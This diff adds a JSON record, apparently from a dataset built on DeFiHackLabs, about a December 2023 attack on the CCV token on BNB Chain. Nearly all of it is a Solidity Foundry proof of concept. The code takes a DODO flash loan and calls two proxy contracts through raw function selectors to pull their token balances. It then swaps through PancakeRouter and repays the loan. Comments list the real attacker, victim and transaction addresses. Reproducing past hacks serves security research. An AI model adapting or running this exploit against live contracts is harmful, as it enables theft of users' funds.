@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20231201_ccv",
+  "slug": "ccv_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "CCV",
+  "attack_date": "2023-12-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "CCV - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\n// @KeyInfo - Total Lost : ~3200 $BUSD\n// Attacker : https://bscscan.com/address/0x835b45d38cbdccf99e609436ff38e31ac05bc502\n// Attack Contract : https://bscscan.com/address/0xb2f22296661ccc5530ebdbabb8264b82e977504d\n// Vulnerable Contract : https://bscscan.com/address/0x37177ccc66ef919894cef37596bbebd76e7a40b2\n// Attack Tx : https://bscscan.com/tx/0x6ba4152db9da45f5751f2c083bf77d4b3385373d5660c51fe2e4382718afd9b4\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IPorxy3717 {}\n\ninterface IPorxye38d {}\n\ninterface IDPPAdvanced {\n    function flashLoan(uint256 baseAmount, uint256 quoteAmount, address assetTo, bytes calldata data) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 CCV = IERC20(0x89c27D81941708dBC9AA4d905443392cb4A8EF73);\n    IERC20 BUSD = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IPorxy3717 proxy3717 = IPorxy3717(0x37177ccC66ef919894CeF37596BBebd76E7A40B2);\n    IPorxye38d proxye38d = IPorxye38d(0xE38d7ff85bB801D35382eeF15eB8263F2c751ecd);\n    IPancakeRouter Router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    IDPPAdvanced DODO = IDPPAdvanced(0x6098A5638d8D7e9Ed2f952d35B2b67c34EC6B476);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 34_739_874 - 1);\n        vm.label(address(proxy3717), \"proxy3717\");\n        vm.label(address(proxye38d), \"proxye38d\");\n    }\n\n    function testExploit() public {\n        BUSD.transfer(address(0x000000000000000000000000000000000000dEaD), BUSD.balanceOf(address(this)));\n        emit log_named_uint(\"Attacker BUSD balance before attack:\", BUSD.balanceOf(address(this)));\n        CCV.approve(address(Router), type(uint256).max);\n        BUSD.approve(address(Router), type(uint256).max);\n        DODO.flashLoan(0, 100_000 * 1e18, address(this), new bytes(1));\n        emit log_named_uint(\"Attacker BUSD balance before attack:\", BUSD.balanceOf(address(this)));\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        require(msg.sender == address(DODO), \"Fail\");\n        (bool success1,) =\n            address(proxy3717).call(abi.encodeWithSelector(bytes4(0x369baafe), CCV.balanceOf(address(proxy3717))));\n        BUSDTOTOKEN();\n        (bool success2,) =\n            address(proxye38d).call(abi.encodeWithSelector(bytes4(0xb7da6a49), BUSD.balanceOf(address(proxye38d))));\n        TOKENTOBUSD();\n\n        BUSD.transfer(address(DODO), 100_000 * 1e18);\n    }\n\n    function BUSDTOTOKEN() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(BUSD);\n        path[1] = address(CCV);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            100_000 * 1e18, 0, path, address(this), block.timestamp\n        );\n    }\n\n    function TOKENTOBUSD() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(CCV);\n        path[1] = address(BUSD);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            CCV.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    fallback() external payable {}\n    receive() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-12/CCV_exp.sol",
+    "is_unlisted": true
+  }
+}
